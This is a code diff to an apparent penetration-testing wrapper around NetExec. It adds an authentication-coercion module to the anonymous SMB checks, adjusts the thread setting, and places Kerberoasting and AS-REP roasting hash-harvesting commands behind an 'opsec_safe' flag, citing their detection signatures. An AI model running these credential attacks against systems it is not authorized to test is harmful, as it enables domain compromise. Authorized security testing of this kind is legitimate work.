@@ -21,6 +21,7 @@ from .runner import fix_permissions
 
 # SMB modules that can run without credentials (null session friendly)
 SMB_ANON_MODULES = [
+    "coerce_plus",
     "enum_ca",
     "enum_cve",
     "ioxidresolver",
@@ -98,7 +99,7 @@ class NxcRunner:
         self.domain = self.config.get('domain', '')
         self.opsec_safe = self.config.get('opsec_safe', False)
         self.timeout = self.config.get('nxc_timeout', 0) or 0
-        self.nxc_threads = self.config.get('nxc_threads', 100)
+        self.nxc_threads = self.config.get('nxc_threads') or self.config.get('threads', 100)
 
         base_output_dir = self.config.get('output_dir', 'scans')
         firm_name = self.config.get('firm_name', 'default')
@@ -369,9 +370,10 @@ class NxcRunner:
         self.run_command(["nxc", "ldap", *targets, *creds, "--password-not-required"], f"{base_log}_passwordnotrequired.txt", dry_run, force)
         self.run_command(["nxc", "ldap", *targets, *creds, "--pso"], f"{base_log}_pso.txt", dry_run, force)
 
-        # Kerberos attacks (hash output files)
-        self.run_command(["nxc", "ldap", *targets, *creds, "--kerberoasting", f"{base_log}_kerberoast.txt"], f"{base_log}_kerberoasting_log.txt", dry_run, force)
-        self.run_command(["nxc", "ldap", *targets, *creds, "--asreproast", f"{base_log}_asreproast.txt"], f"{base_log}_asreproast_log.txt", dry_run, force)
+        # Kerberos attacks (hash output files) - loudly signatured (4769/RC4), opsec-gated
+        if not self.opsec_safe:
+            self.run_command(["nxc", "ldap", *targets, *creds, "--kerberoasting", f"{base_log}_kerberoast.txt"], f"{base_log}_kerberoasting_log.txt", dry_run, force)
+            self.run_command(["nxc", "ldap", *targets, *creds, "--asreproast", f"{base_log}_asreproast.txt"], f"{base_log}_asreproast_log.txt", dry_run, force)
 
         # ---- 3. Authenticated modules ----
         for module in LDAP_AUTH_MODULES:
